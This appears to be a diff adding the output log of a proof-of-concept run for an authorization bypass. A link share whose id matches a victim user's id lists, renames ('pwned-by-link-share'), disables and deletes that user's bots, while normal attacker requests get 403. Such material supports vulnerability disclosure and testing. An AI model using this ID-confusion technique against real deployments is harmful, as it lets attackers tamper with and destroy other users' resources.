@@ -1,0 +1,13 @@
+exit code 0
+victim user id=2 owns bot id=3 (bot-vmpgrow0)
+control: attacker user GET victim bot -> 403
+control: attacker user UPDATE victim bot -> 403
+control: attacker user GET /user/bots -> 200 []
+link share id=2 (read-only, on attacker's own project) == victim user id=2
+link share GET /user/bots -> 200 [{'status': 0, 'id': 3, 'name': 'Victim bot', 'username': 'bot-vmpgrow0', 'bot_owner_id': 2, 'created': '2026-12-17T09:16:01Z', 'updated': '2026-12-17T09:16:01Z'}, {'status': 0, 'id': 4, 'name': 'Victim bot 2', 'username': 'bot-wmpgrow0', 'bot_owner_id': 2, 'created': '2026-12-17T09:16:01Z', 'updated': '2026-12-17T09:16:01Z'}]
+link share GET /user/bots/3 -> 200
+link share UPDATE victim bot -> 200 {'status': 2, 'id': 3, 'name': 'pwned-by-link-share', 'username': 'bot-vmpgrow0', 'bot_owner_id': 2, 'created': '2026-12-17T09:16:01Z', 'updated': '2026-12-17T09:16:01.735895571Z'}
+victim now sees: [{'status': 2, 'id': 3, 'name': 'pwned-by-link-share', 'username': 'bot-vmpgrow0', 'bot_owner_id': 2, 'created': '2026-12-17T09:16:01Z', 'updated': '2026-12-17T09:16:01Z'}, {'status': 0, 'id': 4, 'name': 'Victim bot 2', 'username': 'bot-wmpgrow0', 'bot_owner_id': 2, 'created': '2026-12-17T09:16:01Z', 'updated': '2026-12-17T09:16:01Z'}]
+link share DELETE victim bot 4 -> 200 {'message': 'Successfully deleted.'}
+victim bot list after delete: [{'status': 2, 'id': 3, 'name': 'pwned-by-link-share', 'username': 'bot-vmpgrow0', 'bot_owner_id': 2, 'created': '2026-12-17T09:16:01Z', 'updated': '2026-12-17T09:16:01Z'}]
+PROOF: OK
